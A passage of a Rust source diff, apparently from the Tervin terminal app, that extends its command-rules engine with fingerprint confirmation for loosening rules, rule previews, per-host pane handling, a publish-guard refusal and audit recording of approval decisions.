+        Ok(())
+    })
+}
+
+/// Where a person asked for a fingerprint before a risky approval, ask for one before Tervin's
+/// rules hold less back: switching off the rule would otherwise be the way round the approval.
+pub(crate) fn confirm_loosening(
+    state: &AppState,
+    what: &str,
+) -> std::result::Result<(), CommandError> {
+    use crate::macos::touch_id::{self, Requirement, Verdict};
+
+    let why = match touch_id_requirement(state) {
+        Requirement::Off => return Ok(()),
+        Requirement::Unreadable(why) => why,
+        Requirement::On => match touch_id::sensor().confirm(what) {
+            Verdict::Confirmed => return Ok(()),
+            Verdict::Refused(why) | Verdict::Unavailable(why) => why,
+        },
+    };
+    Err(CommandError::new(
+        "unconfirmed",
+        format!("This was not confirmed, so nothing was changed. {why}"),
+    ))
+}
+
+/// Refuses a change that loosens the rules from anywhere but a workspace window. What calls
+/// a command is a page Tervin ships, and the quick terminal's has no rules on it. Every
+/// workspace window is the same page with the same Settings (#330).
+fn from_the_main_window(window: &tauri::Window) -> Result<()> {
+    if crate::window::is_workspace(window.label()) {
+        return Ok(());
+    }
+    Err(CommandError::new(
+        "not_the_main_window",
+        "Rules are changed in Settings, in Tervin's main window.",
+    ))
+}
+
 #[tauri::command]
 pub fn rules_pending(state: State<'_, Arc<AppState>>) -> Vec<ApprovalRequest> {
     state.rules.pending_requests()
+}
+
+/// What Proofmesh says the edit behind a waiting request reaches (#342).
+///
+/// Takes the request's id and no path: the file is the one the arbiter kept when it raised the
+/// request, and the project is where Tervin put its Thread. Nothing that decides the request
+/// reads the answer.
+#[tauri::command]
+pub async fn approval_impact(
+    state: State<'_, Arc<AppState>>,
+    request_id: tervin_core::RequestId,
+) -> Result<crate::impact::Impact> {
+    use crate::impact::{Impact, Where, WITHIN};
+    // Kept only while the request is held, with the Thread that asked: no pending list is read.
+    let Some((edit, thread)) = state.holds.edit(&request_id) else {
+        return Ok(Impact::Nothing);
+    };
+    // Where Tervin put the Thread, and never the project open now: a Thread outlives a switch.
+    let Some(thread) = thread else {
+        return Ok(Impact::Nothing);
+    };
+    let place = match state.thread_worktree(&thread) {
+        Some(ThreadWorktree {
+            path: root, repo, ..
+        }) => Some(Where { root, repo }),
+        None => {
+            let threads = state.threads.read();
+            let started = threads
+                .get(&thread)
+                .map(|t| t.placement.cwd().to_path_buf());
+            drop(threads);
+            started.and_then(|dir| Where::shared(&dir))
+        }
+    };
+    let Some(place) = place else {
+        return Ok(Impact::Nothing);
+    };
+    Ok(crate::impact::of(&state.proofmesh, edit, place, WITHIN).await)
+}
+
+/// What Proofmesh says of each declaration one file's uncommitted change deletes (#344).
+///
+/// The tree is confined the way [`git_diff`]'s is, and the diff is read here, in the mode Review
+/// draws it in, rather than taken from the window. A Thread's worktree is asked about as the
+/// repository Tervin cut it from. Nothing that accepts or rejects a hunk reads the answer.
+#[tauri::command]
+pub async fn review_deletions(
+    state: State<'_, Arc<AppState>>,
+    path: String,
+    root: Option<String>,
+    mode: DiffMode,
+) -> Result<crate::deletions::Checked> {
+    use crate::deletions::{Change, Checked, MOST_REMOVED, WITHIN};
+    if matches!(mode, DiffMode::Range { .. }) {
+        return Err(CommandError::new(
+            "range_read_only",
+            "The deletion check needs a working tree or index diff.",
+        ));
+    }
+    let git = state.git.clone();
+    let project = state.project_root();
+    let threads = state.thread_worktrees();
+    // A turn for the git work, so reads for the window never take every blocking thread.
+    let Ok(turn) = crate::impact::advisory_turn().await else {
+        return Ok(Checked::Nothing);
+    };
+    let read = blocking(move || {
+        let _turn = turn;
+        let dir = review_root(root, &project, &threads)?;
+        let Some((repo, within)) = review_scope(&git, &dir)? else {
+            return Ok(None);
+        };
+        within_scope(&within, &path)?;
+        // The diff Review draws, in the same mode, so a line here is a line there.
+        let Some(diff) = git
+            .diff_file(&repo, mode.clone(), &path)
+            .map_err(CommandError::from)?
+        else {
+            return Ok(None);
+        };
+        let lines = || diff.hunks.iter().flat_map(|hunk| &hunk.lines);
+        let removed: std::collections::BTreeMap<u32, String> = lines()
+            .filter(|line| line.kind == git_service::DiffLineKind::Removed)
+            .take(MOST_REMOVED + 1)
+            .filter_map(|line| Some((line.old_lineno?, line.content.clone())))
+            .collect();
+        if removed.is_empty() || removed.len() > MOST_REMOVED {
+            return Ok(None);
+        }
+        let added = lines()
+            .filter(|line| line.kind == git_service::DiffLineKind::Added)
+            .take(MOST_REMOVED)
+            .map(|line| line.content.clone())
+            .collect();
+        let Ok(old) = git.old_side(&repo, mode, &path) else {
+            return Ok(None);
+        };
+        let change = Change {
+            old,
+            removed,
+            added,
+        };
+        Ok(Some((repo, path, change)))
+    })
+    .await?;
+    let Some((repo, path, change)) = read else {
+        return Ok(Checked::Nothing);
+    };
+    let cut_from = state
+        .worktrees
+        .read()
+        .values()
+        .find(|worktree| worktree.path == repo)
+        .map(|worktree| worktree.repo.clone());
+    let project = cut_from.unwrap_or(repo);
+    Ok(crate::deletions::of(&state.proofmesh, &project, &path, change, WITHIN).await)
 }
 
 /// What Tervin would do with a command, without running it.
@@ -2386,6 +4181,9 @@ pub struct EvaluationResult {
     pub decision: Decision,
     /// Set when an alias changed what will actually run.
     pub expansion: Option<shell_integration::Expansion>,
+    /// The dispatch this allowed, for the write that carries it out to name. See
+    /// [`crate::origin`].
+    pub origin: Option<u64>,
 }
 
 /// Who is putting a command to Tervin Rules, and whether Tervin will submit it.
@@ -2409,13 +4207,12 @@ pub enum Asker<'a> {
     /// A person pressed a control, and nothing Tervin writes to a pane follows from the
     /// answer.
     ///
-    /// The command palette's zellij rows are the whole of this today: an allow there ends
-    /// in an argv sent to a session's socket, which forms no Block and so writes no ledger
-    /// row for a decision to be attached to. Nothing is recorded, and the cost of that is
-    /// stated where it is paid — `store.ts`'s `runZellijVerb` and
-    /// `tests::zellij_gate::an_allowed_zellij_verb_leaves_nothing_behind_in_the_audit`.
-    /// What *is* recorded is a decision somebody took: [`resolve_request`] writes that row
-    /// when a held request is answered.
+    /// The seam a direct-actuator surface reuses: an allow there ends in an argv the host
+    /// sends somewhere that forms no Block, and so writes no ledger row for a decision to
+    /// be attached to. Nothing in the shipped product takes this arm today, and a surface
+    /// that starts to owes the reader that cost where it is paid. What *is* recorded is a
+    /// decision somebody took: [`resolve_request`] writes that row when a held request is
+    /// answered.
     Person,
     /// A `.tervin/` workflow or notebook step, which `lib/steprunner.ts` submits itself.
     ///
@@ -2449,30 +4246,203 @@ pub async fn rules_evaluate(
     cwd: Option<String>,
     trigger: Option<String>,
     sequence: Option<bool>,
+    pane: Option<String>,
 ) -> Result<EvaluationResult> {
-    let cwd = cwd.unwrap_or_else(|| state.project_root().display().to_string());
-    // No thread: this route is a person or a trigger, and neither has a worktree of its
-    // own. So a path outside the project is reported as outside, and a path inside it is
-    // inside — the `InsideWorktree` reach simply does not arise here, which is honest
-    // rather than incomplete.
-    let ground = state.ground_for(None, &cwd);
-    // Absent reads as false, which is the arm that records nothing. A caller that forgot
-    // the flag under-claims its gate; one that could not be reached at all would be worse.
-    let asker = match (trigger.as_deref(), sequence.unwrap_or(false)) {
-        (Some(name), _) => Asker::Trigger(name),
-        (None, true) => Asker::Step,
-        (None, false) => Asker::Person,
-    };
-    Ok(evaluate_action(
+    let app = state.inner().clone();
+    // Its audit rows can wait seconds for another process's lock on the database, and a
+    // Tokio worker kept waiting is one that cannot carry a denial to an agent (#442).
+    blocking(move || {
+        // Absent reads as false, which is the arm that records nothing. A caller that
+        // forgot the flag under-claims its gate; one that could not be reached at all
+        // would be worse.
+        let asker = match (trigger.as_deref(), sequence.unwrap_or(false)) {
+            (Some(name), _) => Asker::Trigger(name),
+            (None, true) => Asker::Step,
+            (None, false) => Asker::Person,
+        };
+        evaluate_line(
+            &app,
+            &crate::aliases_snapshot(),
+            &command,
+            cwd,
+            pane.as_deref(),
+            asker,
+        )
+    })
+    .await
+}
+
+/// The body of [`rules_evaluate`]: `command` put to the rules where [`line_place`] stands it.
+pub fn evaluate_line(
+    state: &AppState,
+    aliases: &ShellAliases,
+    command: &str,
+    cwd: Option<String>,
+    pane: Option<&str>,
+    asker: Asker<'_>,
+) -> Result<EvaluationResult> {
+    let (host, ground) = line_place(state, cwd, pane)?;
+    Ok(evaluate_action_on(
+        &host,
         &state.rules,
         &state.store,
         &state.origins,
-        &crate::aliases_snapshot(),
-        &command,
-        &cwd,
+        aliases,
+        command,
+        &ground.cwd.clone(),
         asker,
         ground,
+        &crate::publish_guard::Guard::locate,
     ))
+}
+
+/// Where a line put to the rules from the window stands, and on which host: the one place
+/// [`rules_evaluate`] and [`rules_preview`] read it, so a preview answers for the place an
+/// evaluation would.
+///
+/// A named pane stands where its shell last said it was, on the host it said: the window's
+/// cwd for a pane that ssh'd away is its last local one, and this machine's project rules
+/// and grants do not speak for a line that runs elsewhere (#659), as in `ctl::submit_context`.
+/// A line with no Thread named stands where a Thread's worktree does (#626).
+pub fn line_place(
+    state: &AppState,
+    cwd: Option<String>,
+    pane: Option<&str>,
+) -> Result<(String, rules_engine::Ground)> {
+    let (cwd, host) = match pane {
+        Some(id) => state
+            .panes
+            .read()
+            .get(&PaneId::from_external(id))
+            .map(|p| (p.builder.cwd().to_string(), p.builder.host().to_string()))
+            .ok_or_else(|| CommandError::new("no_pane", format!("No pane {id} in this window.")))?,
+        None => (
+            cwd.unwrap_or_else(|| state.project_root().display().to_string()),
+            LOCAL_HOST.to_string(),
+        ),
+    };
+    let ground = if host == LOCAL_HOST {
+        state.ground_at(&cwd)
+    } else {
+        rules_engine::Ground {
+            cwd,
+            ..Default::default()
+        }
+    };
+    Ok((host, ground))
+}
+
+/// What a pane's shell reports for this machine, and what every local context carries.
+const LOCAL_HOST: &str = "local";
+
+/// What Tervin Rules would answer for a line nobody has run (spec 006 US2), the same for the
+/// person in Settings and for an agent through `tervin ctl try-command`.
+#[derive(Debug, Clone, Serialize)]
+pub struct RulePreview {
+    /// `allow`, `ask` or `deny`.
+    pub decision: &'static str,
+    pub reason: String,
+    /// The rule that decided, when one did.
+    pub rule: Option<String>,
+    /// The classifier's check that asks, when no rule did.
+    pub check: Option<String>,
+    /// Tervin's reading of the line, observed: not what decided.
+    pub risk: tervin_core::RiskAssessment,
+    /// Guided mode's sentence for the line, when it has one.
+    pub sentence: Option<String>,
+    /// The line the rules read, when an alias changed it.
+    pub expansion: Option<String>,
+}
+
+/// Put `line` to the rules as `ctx` would, holding, running and recording nothing.
+pub fn preview_line(
+    rules: &RulesEngine,
+    aliases: &ShellAliases,
+    line: &str,
+    ctx: &ActionContext,
+) -> RulePreview {
+    let inspection = inspect_line(line, &ctx.cwd, aliases, None);
+    let effective = inspection
+        .expansion
+        .as_ref()
+        .map_or(line, |e| e.expanded.as_str());
+    let preview = rules.preview(effective, ctx, tervin_core::Answering::Policy);
+    let mut risk = inspection.parse.line;
+    let (decision, reason, check) = match preview.decision {
+        Decision::Allow { reason, .. } => ("allow", reason, None),
+        Decision::Deny { reason, .. } => ("deny", reason, None),
+        Decision::RequireApproval { request } => {
+            let check = request.risk.matched_rule.clone();
+            // The strip's reading knows no project, so a write outside it is not in it (#521).
+            if request.risk.level > risk.level {
+                risk = request.risk;
+            }
+            (
+                "ask",
+                request.reason,
+                preview.rule.is_none().then_some(check).flatten(),
+            )
+        }
+    };
+    RulePreview {
+        decision,
+        reason,
+        rule: preview.rule,
+        check,
+        expansion: inspection.expansion.map(|e| e.expanded),
+        risk,
+        sentence: inspection.parse.explanation,
+    }
+}
+
+/// Try a line against Tervin Rules from Settings, as yours, without running it.
+#[tauri::command]
+pub fn rules_preview(
+    state: State<'_, Arc<AppState>>,
+    command: String,
+    cwd: Option<String>,
+    pane: Option<String>,
+) -> Result<RulePreview> {
+    let (host, ground) = line_place(&state, cwd, pane.as_deref())?;
+    let mut ctx = ActionContext::user(ground.cwd.clone()).standing_in(
+        ground.worktree_root,
+        ground.project_root,
+        ground.home,
+    );
+    ctx.ground.repository = ground.repository;
+    ctx.host = host;
+    Ok(preview_line(
+        &state.rules,
+        &crate::aliases_snapshot(),
+        &command,
+        &ctx,
+    ))
+}
+
+/// The open project's `.tervin/policy.yaml`, read now and put in force as it may be.
+#[tauri::command]
+pub async fn rules_project(
+    state: State<'_, Arc<AppState>>,
+) -> Result<crate::project_rules::ProjectPolicy> {
+    let state = state.inner().clone();
+    blocking(move || Ok(crate::project_rules::reload(&state, &state.project_root()))).await
+}
+
+/// Approve the bytes of `.tervin/policy.yaml` the window showed, or withdraw (`digest: null`),
+/// for the project `root` the window read it from, whichever project is open now.
+#[tauri::command]
+pub async fn rules_project_answer(
+    window: tauri::Window,
+    state: State<'_, Arc<AppState>>,
+    root: String,
+    digest: Option<String>,
+) -> Result<crate::project_rules::ProjectPolicy> {
+    from_the_main_window(&window)?;
+    let state = state.inner().clone();
+    blocking(move || {
+        crate::project_rules::answer(&state, std::path::Path::new(&root), digest.as_deref())
+    })
+    .await
 }
 
 /// The body of [`rules_evaluate`], with the four things it reads passed in.
@@ -2495,6 +4465,37 @@ pub fn evaluate_action(
     asker: Asker<'_>,
     ground: rules_engine::Ground,
 ) -> EvaluationResult {
+    evaluate_action_on(
+        LOCAL_HOST,
+        rules,
+        store,
+        origins,
+        aliases,
+        command,
+        cwd,
+        asker,
+        ground,
+        &crate::publish_guard::Guard::locate,
+    )
+}
+
+/// [`evaluate_action`] for a line that runs on `host`.
+#[allow(
+    clippy::too_many_arguments,
+    reason = "evaluate_action's, the host the line runs on, and where publish-guard is"
+)]
+fn evaluate_action_on(
+    host: &str,
+    rules: &RulesEngine,
+    store: &block_engine::Store,
+    origins: &crate::origin::PendingOrigins,
+    aliases: &ShellAliases,
+    command: &str,
+    cwd: &str,
+    asker: Asker<'_>,
+    ground: rules_engine::Ground,
+    publish_guard: &dyn Fn() -> Option<crate::publish_guard::Guard>,
+) -> EvaluationResult {
     let expansion = aliases.expand_command_line(command);
     let effective = if expansion.changed() {
         expansion.expanded.as_str()
@@ -2505,31 +4506,15 @@ pub fn evaluate_action(
     // Two of the three arms are the user, and that is the settled answer rather than a
     // gap: a `.tervin/` step is asked for by the person who read every line of the
     // sequence and pressed Run. See [`Asker`], and docs/ARCHITECTURE.md for the argument.
-    let ctx = match asker {
+    let mut ctx = match asker {
         Asker::Trigger(name) => ActionContext::trigger(name, cwd),
         Asker::Step | Asker::Person => ActionContext::user(cwd),
     }
     .standing_in(ground.worktree_root, ground.project_root, ground.home);
-    let decision = rules.evaluate(effective, ActionKind::Command, &ctx);
-
-    // Written for the two askers whose allow Tervin acts on by writing bytes into a pane,
-    // and the asymmetry with the third is the point rather than an omission.
-    //
-    // For a trigger it is the only record that anything was ever proposed, because a
-    // trigger asks with nobody watching. For a step somebody *is* watching, and the row
-    // exists for a different reason: those bytes become a Block and a Block becomes a
-    // ledger Run, and until this row existed that Run said `Gate::Ungated` — *no rule
-    // asked about this* — beside a command Tervin had held and enforceably allowed. An
-    // under-claim is still a false sentence in the one table this product asks to be
-    // believed about. `Asker::Person` writes nothing because nothing follows from its
-    // allow that anybody could later be misled about; `crates/session-manager/src/zellij.rs`
-    // is where that cost is stated.
-    //
-    // The same two rows `TervinArbiter` writes for an agent, and in the same words.
-    //
-    // Nothing is written for `RequireApproval`: the decision is still the user's at
-    // that point, and `rules_resolve` records it when they make it. A row saying
-    // "held" here would be Tervin recording a decision nobody had taken.
+    ctx.ground.repository = ground.repository;
+    ctx.host = host.to_string();
+    // Before the request can be held: a person may answer it at once, and the answer's row
+    // has to come after this one (#502). Who writes it, and why, is said below.
     if !matches!(asker, Asker::Person) {
         let _ = store.append_audit(
             None,
@@ -2542,12 +4527,77 @@ pub fn evaluate_action(
             None,
             None,
         );
+    }
+    // A trigger's or step's request is parked as it is held, before any resolver can take it,
+    // so the approval that follows reaches the dispatch it allows (#306).
+    let trigger = match asker {
+        Asker::Trigger(name) => Some(name),
+        Asker::Step | Asker::Person => None,
+    };
+    // Spec 026 FR-002, as the arbiter does for an agent: before the rules, so a refusal holds
+    // nothing. Only here, where the repository it reads is the one the line runs in.
+    let scanned = (host == LOCAL_HOST && crate::publish_guard::scans(effective))
+        .then(publish_guard)
+        .flatten()
+        .and_then(|guard| {
+            let shown = serde_json::json!({ "command": effective });
+            guard.check("Bash", &shown, cwd, crate::publish_guard::BUDGET)
+        });
+    let refused_by = scanned.as_ref().map(|refused| refused.authority.clone());
+    let mut decision = if let Some(refused) = scanned {
+        Decision::Deny {
+            reason: refused.reason,
+            matched_rule: None,
+        }
+    } else if matches!(asker, Asker::Person) {
+        rules.evaluate(effective, ActionKind::Command, &ctx)
+    } else {
+        rules.evaluate_waiting(
+            effective,
+            ActionKind::Command,
+            None,
+            &ctx,
+            tervin_core::Answering::Policy,
+            |request| {
+                origins.park(request.id.as_str(), trigger, command, cwd, |id| {
+                    rules.is_pending(&tervin_core::RequestId::from_external(id))
+                })
+            },
+        )
+    };
+
+    let mut origin = None;
+
+    // Written for the two askers whose allow Tervin acts on by writing bytes into a pane,
+    // and the asymmetry with the third is the point rather than an omission.
+    //
+    // For a trigger it is the only record that anything was ever proposed, because a
+    // trigger asks with nobody watching. For a step somebody *is* watching, and the row
+    // exists for a different reason: those bytes become a Block and a Block becomes a
+    // ledger Run, and until this row existed that Run said `Gate::Ungated` — *no rule
+    // asked about this* — beside a command Tervin had held and enforceably allowed. An
+    // under-claim is still a false sentence in the one table this product asks to be
+    // believed about. `Asker::Person` writes nothing because nothing follows from its
+    // allow that anybody could later be misled about; the variant's own doc comment is
+    // where that cost is stated.
+    //
+    // The same two rows `TervinArbiter` writes for an agent, and in the same words.
+    //
+    // Nothing is written for `RequireApproval`: the decision is still the user's at
+    // that point, and `rules_resolve` records it when they make it. A row saying
+    // "held" here would be Tervin recording a decision nobody had taken.
+    if !matches!(asker, Asker::Person) {
         // The answer, in the words the arbiter uses for an agent's. `recorded` is where it
         // landed, and the ledger reads the gate for this command back out of that row —
         // so the Run says which decision let it through instead of `Ungated`, which is
         // what it said while the row was unreachable.
         let decided = match &decision {
             Decision::Allow { reason, .. } => Some(("allowed", reason.clone())),
+            // A scan's report by its first line, as spec 026 has it.
+            Decision::Deny { reason, .. } if refused_by.is_some() => Some((
+                "denied",
+                reason.lines().next().unwrap_or_default().to_string(),
+            )),
             Decision::Deny { reason, .. } => Some(("denied", reason.clone())),
             Decision::RequireApproval { .. } => None,
         };
@@ -2559,13 +4609,20 @@ pub fn evaluate_action(
                     effective,
                     "decided",
                     Some(verdict),
-                    Some("tervin"),
+                    Some(refused_by.as_deref().unwrap_or("tervin")),
                     None,
                     None,
                     Some(&reason),
                 )
                 .ok()
         });
+        // Tervin sends this itself, so not unrecorded (#587).
+        if matches!(decision, Decision::Allow { .. }) && recorded.is_none() {
+            decision = Decision::Deny {
+                reason: crate::recorder::NOT_RECORDED.to_string(),
+                matched_rule: None,
+            };
+        }
 
         // The other half of the record, and the half the ledger reads. The audit rows say
         // who asked and what they were told; this says which command *may* be about to be
@@ -2587,10 +4644,8 @@ pub fn evaluate_action(
         // command under something else's name. `pty_write` promotes it when the write
         // actually happens.
         //
-        // Only on `Allow`, which is the only answer that leads to a submit without a
-        // person: a denial sends nothing, and an approval is answered later by
-        // `rules_resolve` and reaches a prompt minutes after this returns — outside the
-        // window, and left as the under-claim it was.
+        // Only on `Allow`: a denial sends nothing, and a request held for a person was
+        // parked above and becomes its origin when `resolve_request` records the approval.
         //
         // `command` and not `effective`: the gate reads the expansion because the risk of
         // `deploy` is the risk of what `deploy` runs, but the pane is sent the words that
@@ -2598,27 +4653,30 @@ pub fn evaluate_action(
         // nothing for every aliased command.
         if matches!(decision, Decision::Allow { .. }) {
             let at = tervin_core::now();
-            match asker {
+            origin = match asker {
                 // The name is what makes the ledger's *Who* column say something other
                 // than `human` about work nobody was present for.
                 Asker::Trigger(name) => {
-                    origins.gated_for_trigger(name, command, cwd, recorded.as_deref(), at)
+                    Some(origins.gated_for_trigger(name, command, cwd, recorded.as_deref(), at))
                 }
                 // A step is the user and stays the user. The origin it leaves names
                 // `Actor::Human`, which is the value the ledger reaches for a Block
                 // nothing claimed — so this settles the gate and cannot move the name.
-                Asker::Step => origins.gated_for_a_step(command, cwd, recorded.as_deref(), at),
+                Asker::Step => {
+                    Some(origins.gated_for_a_step(command, cwd, recorded.as_deref(), at))
+                }
                 // Nothing was recorded for a person, so nothing reaches here. Spelled out
                 // rather than caught by a wildcard, because a fourth asker added above
                 // has to answer this question too.
-                Asker::Person => {}
-            }
+                Asker::Person => None,
+            };
         }
     }
 
     EvaluationResult {
         decision,
         expansion: expansion.changed().then_some(expansion),
+        origin,
     }
 }
 
@@ -2642,7 +4700,7 @@ pub struct CommandInspection {
     /// declines to emulate. Each sentence names a thing that was not taken into
     /// account, because an empty alias table means either "you have no aliases" or
     /// "Tervin could not read them", and the second one makes every tier here a tier
-    /// for a line that may not be the one that runs. `SettingsPanel` draws the same
+    /// for a line that may not be the one that runs. Settings draws the same
     /// distinction for agent accounts; a strip that classifies `deploy` as typed while
     /// the shell would have expanded it is the same omission with a worse consequence.
     pub caveats: Vec<String>,
@@ -2691,7 +4749,9 @@ pub fn command_inspect(
         .filter(|c| !c.is_empty())
         .unwrap_or_else(|| state.project_root().display().to_string());
 
-    inspect_line(&line, &cwd, &crate::aliases_snapshot())
+    // Spec 054, FR-028: nothing records a pane's environment, so the strip reads no
+    // repository and passes no execution evidence in 054.
+    inspect_line(&line, &cwd, &crate::aliases_snapshot(), None)
 }
 
 /// The body of [`command_inspect`], with the two things it reads passed in.
@@ -2699,7 +4759,17 @@ pub fn command_inspect(
 /// Separated so the claim that matters here can be tested without a window: the
 /// aliases are a process-wide snapshot and the project root lives in `AppState`, and
 /// neither is what these assertions are about.
-pub fn inspect_line(line: &str, cwd: &str, aliases: &ShellAliases) -> CommandInspection {
+///
+/// `execution` is where the line will run, as a caller observed it (spec 054, FR-028):
+/// with it, the rules engine may read the repository there for `git checkout <name>`.
+/// Every caller passes `None` in 054, because nothing records a pane's environment yet;
+/// recording it is a change to the shell-integration hooks with its own plan and review.
+pub fn inspect_line(
+    line: &str,
+    cwd: &str,
+    aliases: &ShellAliases,
+    execution: Option<&rules_engine::Execution>,
+) -> CommandInspection {
     let expansion = aliases.expand_command_line(line);
     let effective = if expansion.changed() {
         expansion.expanded.as_str()
@@ -2707,7 +4777,10 @@ pub fn inspect_line(line: &str, cwd: &str, aliases: &ShellAliases) -> CommandIns
         line
     };
 
-    let mut parse = rules_engine::inspect(effective, cwd);
+    let mut parse = match execution {
+        Some(context) => rules_engine::inspect_in(effective, context),
+        None => rules_engine::inspect(effective, cwd),
+    };
 
     // A shell function is not an alias and does not expand: its body is code inside the
     // user's shell, which Tervin cannot read. The classifier meets an unknown program
@@ -2836,11 +4909,39 @@ fn mark_observed(risk: &mut tervin_core::RiskAssessment) {
 #[tauri::command]
 pub async fn rules_resolve(
     state: State<'_, Arc<AppState>>,
+    app: AppHandle,
+    window: tauri::Window,
     request_id: String,
     outcome: ApprovalOutcome,
 ) -> Result<serde_json::Value> {
-    let app = state.inner().clone();
-    blocking(move || Ok(resolve_request(&app, &request_id, outcome))).await
+    let shared = state.inner().clone();
+    let id = request_id.clone();
+    let answer = blocking(move || Ok(resolve_request(&shared, &id, outcome, "user"))).await?;
+    // Every other workspace window's sheet asked the same question, and a sequence held in
+    // one of them waits on this answer (#330). Told as a banner's answer is told, and only
+    // for a decision: the window that asked reads it from this return instead.
+    if answer["result"].as_str().is_some_and(told_to_other_windows) {
+        let payload = serde_json::json!({
+            "requestId": request_id,
+            "result": answer["result"],
+            "command": answer["command"],
+            "origin": answer["origin"],
+            "notice": serde_json::Value::Null,
+            "via": serde_json::Value::Null,
+        });
+        for label in app.webview_windows().into_keys() {
+            if crate::window::is_workspace(&label) && label != window.label() {
+                let _ = app.emit_to(label, APPROVAL_RESOLVED_EVENT, &payload);
+            }
+        }
+    }
+    Ok(answer)
+}
+
+/// Whether an answer from one window is told to the others: each that took the request out of the
+/// pending set, so no window goes on offering it (#501).
+fn told_to_other_windows(result: &str) -> bool {
+    matches!(result, "approved" | "denied" | "re_evaluate" | UNDELIVERED)
 }
 
 /// The body of [`rules_resolve`], reachable without a webview.
@@ -2854,16 +4955,21 @@ pub async fn rules_resolve(
 /// places that could drift on what a denial means. There is one path and every surface
 /// runs it.
 ///
-/// The two `append_audit` calls stay inside this function rather than moving up to the
-/// caller, and that placement is the point: they are the whole of what makes a decision
-/// reviewable afterwards, and a caller that had to remember to write them is a caller
-/// that can forget. `ReEvaluate` and `Unknown` write nothing on purpose — an edit has
-/// not been decided on yet, and an id the engine is not holding is a surface answering
-/// late, not a decision.
+/// Both rows are queued inside this function rather than by the caller, and that placement
+/// is the point: they are the whole of what makes a decision reviewable afterwards, and a
+/// caller that had to remember to write them is a caller that can forget. It returns once
+/// they have been attempted. `Unknown` writes nothing on purpose — an id the engine is not
+/// holding is a surface answering late, not a decision. `ReEvaluate` writes the denial of the
+/// original and nothing about the edited text, which nobody has been asked about yet.
 ///
 /// Slice 18.4b added the one thing above the engine call, and its placement is the same
 /// argument: [`confirm_high_risk`] runs here rather than in the sheet, so the banner and
 /// the menu bar extra cannot be two ways around it.
+///
+/// `actor` is who the two audit rows say decided: `"user"` from every surface in this
+/// window, and the `external tool “<name>”` frame from the control socket (spec 030), whose
+/// name is the caller's own claim. Written into the rows and nowhere else, so who answered
+/// cannot change what the answer does.
 ///
 /// Returns what the renderer reads: the outcome as a word, and the command to run when
 /// the decision produced one.
@@ -2871,6 +4977,7 @@ pub fn resolve_request(
     state: &Arc<AppState>,
     request_id: &str,
     outcome: ApprovalOutcome,
+    actor: &str,
 ) -> serde_json::Value {
     let id = tervin_core::RequestId::from_external(request_id);
 
@@ -2881,67 +4988,304 @@ pub fn resolve_request(
     //
     // `None` is a request the engine is not holding, which the arm below already answers
     // as `unknown`: there is nothing to gate and nothing to run.
+    let mut touch_id = false;
     if let Some(request) = pending_request(state, &id) {
-        if let Some(refusal) = confirm_high_risk(state, &request, &outcome) {
-            return refusal;
+        // An answer a once-only request does not take is refused before anyone is asked
+        // for a fingerprint: confirming an answer that cannot be put through would ask
+        // for a touch and then say no anyway. `resolve` checks again under its lock,
+        // which is the check that holds.
+        if request.once_only {
+            if let Some(reason) = rules_engine::once_only_refusal(&outcome) {
+                return serde_json::json!({ "result": ONCE_ONLY, "command": null, "reason": reason });
+            }
+        }
+        match confirm_high_risk(state, &request, &outcome) {
+            Ok(confirmed) => touch_id = confirmed,
+            Err(refusal) => return refusal,
         }
     }
 
-    let result = state.rules.resolve(&id, outcome);
+    // Before the hold is released: the call the answer is about, written on its rows (#303).
+    let call = state.holds.call(&id);
+    let (result, granted) = state.rules.resolve_held(&id, outcome);
+    // Settled by the one resolver that took the request from the engine, never by another
+    // that found it gone (#306).
+    let parked = match &result {
+        rules_engine::ResolveResult::Approved { .. }
+        | rules_engine::ResolveResult::Denied { .. }
+        | rules_engine::ResolveResult::ReEvaluate { .. } => {
+            crate::state::withdraw_banner(&state.recorder, &id, crate::macos::notify::withdraw);
+            state.origins.unpark(id.as_str())
+        }
+        _ => None,
+    };
 
-    let (kind, command) = match &result {
+    let (kind, command, origin) = match &result {
         rules_engine::ResolveResult::Approved {
             request,
             command,
             scope,
         } => {
-            let _ = state.store.append_audit(
-                request.thread_id.as_ref(),
-                "user",
-                &request.action,
-                "decided",
-                Some("approved"),
-                Some("tervin"),
-                Some(scope.label()),
-                serde_json::to_string(&request.risk).ok().as_deref(),
-                None,
+            // What the person alone was shown while it waited is not kept (044 D10).
+            let mut kept = request.risk.clone();
+            kept.reasons
+                .retain(|reason| !reason.starts_with(crate::ctl::SHOWN_NOT_KEPT));
+            let row = AuditRecord {
+                scope: Some(scope.label().to_string()),
+                risk: serde_json::to_string(&kept).ok(),
+                detail: touch_id.then(|| TOUCH_ID_CONFIRMED.to_string()),
+                call_id: call.clone(),
+                ..audit_row(
+                    request.thread_id.as_ref(),
+                    actor,
+                    &request.action,
+                    "decided",
+                    Some("approved"),
+                )
+            };
+            // Wake the agent, if one is blocked on this, in the job that writes the row: an
+            // approval waits for its row (the owner's rule of 2026-12-10), so nothing may run
+            // on one Tervin has not tried to record, and nothing between the two moves it past
+            // the hold's end. A job that panicked is answered no rather than left waiting (#502).
+            // A grant wider than once goes in force in the same job, after the row is attempted
+            // and before the agent is woken: one whose job panicked leaves none (#609), one the
+            // agent did not hear leaves none (#621), and one SQLite refused stands, as the
+            // person's approval does (#587).
+            // What the approval owes if its adapter never says the agent heard it. It carries the
+            // approval's scope, so it is read as about the approval and no refusal (#688).
+            let unheard = AuditRecord {
+                detail: Some(UNDELIVERED_APPROVAL.to_string()),
+                scope: Some(scope.label().to_string()),
+                call_id: call.clone(),
+                ..audit_row(
+                    request.thread_id.as_ref(),
+                    "tervin",
+                    &request.action,
+                    "decided",
+                    Some(UNDELIVERED),
+                )
+            };
+            // What it is followed by when the agent had stopped waiting, or gone: the record and
+            // the person are told it did not hear this, rather than left with `approved` (#500,
+            // #501).
+            let late = AuditRecord {
+                detail: Some(UNDELIVERED_DETAIL.to_string()),
+                scope: Some(scope.label().to_string()),
+                call_id: call.clone(),
+                ..audit_row(
+                    request.thread_id.as_ref(),
+                    "tervin",
+                    &request.action,
+                    "decided",
+                    Some(UNDELIVERED),
+                )
+            };
+            let browse = browse_approval(&request.action, request.kind);
+            let heard = Arc::new(std::sync::atomic::AtomicBool::new(false));
+            let (rules, holds, waking, told) = (
+                Arc::clone(&state.rules),
+                Arc::clone(&state.holds),
+                id.clone(),
+                Arc::clone(&heard),
             );
-            // Wake the agent, if one is blocked on this. Inside the same match arm as
-            // the audit row rather than after the `match`, so the answer an agent is
-            // given and the answer the log records are decided in one place and cannot
-            // come apart — `ReEvaluate` and `Unknown` deliberately wake nothing, because
